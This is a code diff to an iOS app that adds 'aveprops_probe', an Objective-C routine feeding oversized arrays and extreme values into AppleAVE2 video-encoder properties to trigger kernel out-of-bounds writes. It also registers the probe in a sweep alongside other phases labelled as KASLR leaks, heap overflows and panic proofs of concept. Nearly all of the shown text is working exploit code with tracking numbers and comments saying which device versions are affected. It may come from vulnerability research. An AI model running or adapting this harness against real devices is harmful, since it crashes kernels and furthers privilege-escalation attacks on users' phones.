@@ -7614,6 +7614,146 @@ static void vtstream_probe(void)
     printf("[vtst] done - no fault\n");
 }
 
+
+// ===== aveprops_probe: AVE2 property-gate wave (112470/112689/112466) =====
+// Live on ALL iOS 18.x (fixed 26.7.2/27.2 only). From duper-cves
+// 10_video_codec_kexts/FINDINGS.md:
+//  - 112470: AVE_Prop_HEVC_SetDPBRequirements CFArray >17 pairs -> VPS
+//    layer-set OOB write past 0x1018 kalloc wrapper + stack counts[i].
+//  - 112689: five unbounded MCTF/LRME keys x {4,64,4096} -> mctf panic family.
+//  - 112468-family: parameter-set count axes via session props.
+// May panic (kernel OOB write in AppleAVE2).
+
+static void aveprops_output_cb(void *refcon, void *srcFrame,
+                               OSStatus status, VTEncodeInfoFlags flags,
+                               CMSampleBufferRef sb)
+{
+    (void)refcon; (void)srcFrame; (void)status; (void)flags; (void)sb;
+}
+
+static void aveprops_probe(void)
+{
+    log_line("[i] aveprops: AVE2 property-gate wave start\n");
+    sum_line("aveprops: 112470/112689 property sweep start");
+
+    // ---------- 112470: DPBRequirements oversized CFArray ----------
+    // candidate key spellings seen in AVE plugin/daemon property tables
+    const char *dpb_keys[] = {
+        "AVE_Prop_HEVC_SetDPBRequirements",
+        "HEVCSetDPBRequirements",
+        "DPBRequirements",
+        "SetDPBRequirements",
+        "kAVEPropHEVCSetDPBRequirements",
+    };
+    for (int ki = 0; ki < 5; ki++) {
+        VTCompressionSessionRef s = NULL;
+        OSStatus st = VTCompressionSessionCreate(
+            kCFAllocatorDefault, 1280, 720, kCMVideoCodecType_HEVC,
+            NULL, NULL, NULL, aveprops_output_cb, NULL, &s);
+        if (st != noErr || !s) { sum_line("aveprops: create fail st=%d", (int)st); return; }
+        VTSessionSetProperty(s, kVTCompressionPropertyKey_RealTime, kCFBooleanTrue);
+        // build CFArray of pair-dicts, sizes bracketing the >17 bound
+        static const int counts[] = { 16, 17, 18, 24, 32, 64, 128 };
+        for (int ci = 0; ci < 7; ci++) {
+            int cnt = counts[ci];
+            NSMutableArray *pairs = [NSMutableArray array];
+            for (int i = 0; i < cnt; i++) {
+                [pairs addObject:@{@"poc": @(i), @"ref": @(i & 0xF),
+                                    @"layer": @(i % 4), @"tid": @(i % 8)}];
+            }
+            OSStatus ps = VTSessionSetProperty(s, CFSTR(dpb_keys[ki]),
+                (__bridge CFTypeRef)pairs);
+            printf("[i] aveprops: dpb key=%s cnt=%d st=%d%s\n",
+                   dpb_keys[ki], cnt, (int)ps,
+                   ps == noErr ? " <<<ACCEPTED" : "");
+            if (ps == noErr) {
+                // drive a few frames so the composed blob reaches the kext
+                NSDictionary *attrs = @{
+                    (id)kCVPixelBufferIOSurfacePropertiesKey: @{}};
+                CVPixelBufferRef pb = NULL;
+                if (CVPixelBufferCreate(kCFAllocatorDefault, 1280, 720,
+                    kCVPixelFormatType_420YpCbCr8BiPlanarVideoRange,
+                    (__bridge CFDictionaryRef)attrs, &pb) == kCVReturnSuccess) {
+                    for (int i = 0; i < 16; i++)
+                        VTCompressionSessionEncodeFrame(s, pb,
+                            CMTimeMake(i, 30), kCMTimeInvalid, NULL, NULL, NULL);
+                    VTCompressionSessionCompleteFrames(s, kCMTimeInvalid);
+                    CFRelease(pb);
+                }
+                printf("[i] aveprops: dpb key=%s cnt=%d frames sent\n",
+                       dpb_keys[ki], cnt);
+            }
+        }
+        VTCompressionSessionInvalidate(s);
+    }
+
+    // ---------- 112689: MCTF/LRME unbounded keys ----------
+    const char *mctf_keys[] = {
+        "LRMERSPassNum", "MCTFEdgeCount", "MCTFEdgeThresh",
+        "MCTFMaxNextRefNum", "MCTFRampUpFrameNum",
+    };
+    const int32_t mctf_vals[] = { 4, 64, 4096, 65535 };
+    for (int ki = 0; ki < 5; ki++) {
+        for (int vi = 0; vi < 4; vi++) {
+            VTCompressionSessionRef s = NULL;
+            OSStatus st = VTCompressionSessionCreate(
+                kCFAllocatorDefault, 1280, 720, kCMVideoCodecType_HEVC,
+                NULL, NULL, NULL, aveprops_output_cb, NULL, &s);
+            if (st != noErr || !s) continue;
+            VTSessionSetProperty(s, kVTCompressionPropertyKey_RealTime,
+                                 kCFBooleanTrue);
+            OSStatus ps = VTSessionSetProperty(s, CFSTR(mctf_keys[ki]),
+                (__bridge CFTypeRef)@(mctf_vals[vi]));
+            printf("[i] aveprops: mctf %s=%d st=%d%s\n", mctf_keys[ki],
+                   mctf_vals[vi], (int)ps, ps == noErr ? " <<<ACCEPTED" : "");
+            if (ps == noErr) {
+                NSDictionary *attrs = @{
+                    (id)kCVPixelBufferIOSurfacePropertiesKey: @{}};
+                CVPixelBufferRef pb = NULL;
+                if (CVPixelBufferCreate(kCFAllocatorDefault, 1280, 720,
+                    kCVPixelFormatType_420YpCbCr8BiPlanarVideoRange,
+                    (__bridge CFDictionaryRef)attrs, &pb) == kCVReturnSuccess) {
+                    for (int i = 0; i < 32; i++)
+                        VTCompressionSessionEncodeFrame(s, pb,
+                            CMTimeMake(i, 30), kCMTimeInvalid, NULL, NULL, NULL);
+                    VTCompressionSessionCompleteFrames(s, kCMTimeInvalid);
+                    CFRelease(pb);
+                }
+                printf("[i] aveprops: mctf %s=%d frames sent\n",
+                       mctf_keys[ki], mctf_vals[vi]);
+            }
+            VTCompressionSessionInvalidate(s);
+        }
+    }
+
+    // ---------- 112468-family: PS/parameter-set count axes ----------
+    const char *ps_keys[] = {
+        "NumberOfParameterSets", "AVCNumberOfParameterSets",
+        "HEVCNumberOfParameterSets", "ParameterSetCount",
+        "NumParameterSets", "DPBSize",
+    };
+    const int32_t ps_vals[] = { 18, 32, 64, 256, 1024, 65535 };
+    for (int ki = 0; ki < 6; ki++) {
+        for (int vi = 0; vi < 6; vi++) {
+            VTCompressionSessionRef s = NULL;
+            OSStatus st = VTCompressionSessionCreate(
+                kCFAllocatorDefault, 1280, 720, kCMVideoCodecType_HEVC,
+                NULL, NULL, NULL, aveprops_output_cb, NULL, &s);
+            if (st != noErr || !s) continue;
+            VTSessionSetProperty(s, kVTCompressionPropertyKey_RealTime,
+                                 kCFBooleanTrue);
+            OSStatus ps = VTSessionSetProperty(s, CFSTR(ps_keys[ki]),
+                (__bridge CFTypeRef)@(ps_vals[vi]));
+            printf("[i] aveprops: ps %s=%d st=%d%s\n", ps_keys[ki],
+                   ps_vals[vi], (int)ps, ps == noErr ? " <<<ACCEPTED" : "");
+            VTCompressionSessionInvalidate(s);
+        }
+    }
+
+    sum_line("aveprops: sweep done - kernel alive");
+    log_line("[i] aveprops: done\n");
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -7781,6 +7921,7 @@ static void vtstream_probe(void)
         SWEEP_PHASE(aks_oob_probe);         // 65343 AppleKeyStore OOB read -> KASLR
         SWEEP_PHASE(pfroute_probe);        // 20698 PF_ROUTE GENMASK heap overflow - may panic
         SWEEP_PHASE(ave_ntl_probe);        // 112705 AVE2 NumberOfTemporalLayers OOB - may panic (videocodecd)
+        SWEEP_PHASE(aveprops_probe);      // 112470/112689/112468 AVE2 property-gate wave - may panic
         SWEEP_PHASE(ave_alpha_probe);      // 112468/9/70 Hcamael OOB write (panic CONFIRMED on 26.6.2) - may panic
         SWEEP_PHASE(ave_malsurf_probe);    // 64747 malformed IOSurface -> AVE_CalcBufSizeOf* overflow - may panic
         SWEEP_PHASE(ave_res_probe);        // 112705 huge-res OOB write (Lak453 panic PoC) - may panic
